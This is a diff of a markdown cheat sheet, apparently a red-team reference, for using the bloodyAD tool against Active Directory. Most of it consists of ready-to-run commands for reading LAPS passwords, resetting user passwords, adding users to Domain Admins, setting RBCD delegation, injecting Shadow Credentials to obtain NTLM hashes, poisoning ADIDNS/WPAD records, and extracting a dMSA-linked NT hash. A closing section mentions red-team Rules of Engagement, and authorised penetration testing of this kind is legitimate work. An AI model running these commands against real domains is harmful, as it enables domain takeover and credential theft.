@@ -40,6 +40,7 @@ bloodyAD --host <DC_IP> -d <domain> -u <username> -k <command>
 ### 1. Object and Attribute Enumeration
 
 If you need to read a specific attribute (e.g., LAPS passwords, LAPS properties, quota sizes).
+
 ```bash
 bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass get object target_user --attr ms-Mcs-AdmPwd
 ```
@@ -47,6 +48,7 @@ bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass get object target_u
 ### 2. ForceChangePassword (Reset Target User Password)
 
 If you hold `ForceChangePassword`, `GenericWrite`, or `GenericAll` over a user.
+
 ```bash
 bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass set password target_user 'NewP@ssw0rd123!'
 ```
@@ -54,6 +56,7 @@ bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass set password target
 ### 3. Group Modification (Add user to Domain Admins)
 
 If you hold `AddMember`, `WriteProperty`, or `GenericAll` over a Group.
+
 ```bash
 bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass add groupMember 'Domain Admins' target_user
 ```
@@ -61,6 +64,7 @@ bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass add groupMember 'Do
 ### 4. Resource-Based Constrained Delegation (RBCD)
 
 If you hold `GenericAll` or `GenericWrite` over a Computer object, you can set the `msDS-AllowedToActOnBehalfOfOtherIdentity` attribute.
+
 ```bash
 bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass add rbcd TARGET_COMPUTER '$ATTACKER_COMPUTER'
 ```
@@ -70,23 +74,28 @@ bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass add rbcd TARGET_COM
 ### 5. Shadow Credentials (KeyCredentialLink)
 
 If you have `GenericWrite` or `GenericAll` on a user or computer.
+
 ```bash
 # Injects a KeyCredentialLink. BloodyAD will automatically attempt to PKINIT and get the NTLM hash
 bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass add shadowCredentials target_user
 ```
+
 *(If the automatic unpac fails, BloodyAD saves the certificate. Use `certipy auth -pfx <cert>.pfx` to authenticate manually.)*
 
 ### 6. Proxying and Pivoting
 
 BloodyAD relies extensively on standard network sockets and parses environment variables. It works seamlessly through SOCKS proxies via `proxychains`.
+
 ```bash
 proxychains bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass get object target_user
 ```
+
 *(Note for Proxychains: ensure `/etc/proxychains4.conf` or `/etc/proxychains.conf` points to your SOCKS port, e.g. Chisel or SSH SOCKS).*
 
 ### 7. DNS Record Manipulation
 
 Used to hijack WPAD, internal resources, or relay targets by poisoning `ADIDNS`.
+
 ```bash
 # Add an A record pointing evil_wpad.contoso.local to 192.168.1.50
 bloodyAD -H 10.10.10.10 -d contoso.local -u attacker -p pass add dnsRecord evil_wpad 192.168.1.50
@@ -154,11 +163,10 @@ bloodyAD ... get object attacker --attr objectSid
 bloodyAD ... set object 'dmsa$' msDS-GroupMSAMembership --raw --b64 -v '<base64_sd>'
 ```
 
-5. Auth as dMSA (`certipy auth -pfx dmsa.pfx`) → ccache.
+1. Auth as dMSA (`certipy auth -pfx dmsa.pfx`) → ccache.
 2. `badS4U2self ... --dmsa` → extracts the superseded account's NT hash from the dMSA key package.
 
 ## Anti-Patterns
-
 
 - Modifying standard Domain Admin passwords or altering live production `Domain Admins` groups is extremely noisy and often forbidden by red-team Rules of Engagement. Prefer Shadow Credentials or RBCD on computer accounts whenever possible.
 - Do not skip `-u <username>` when using `-k` — without it bloodyAD fails to identify the authenticated principal.
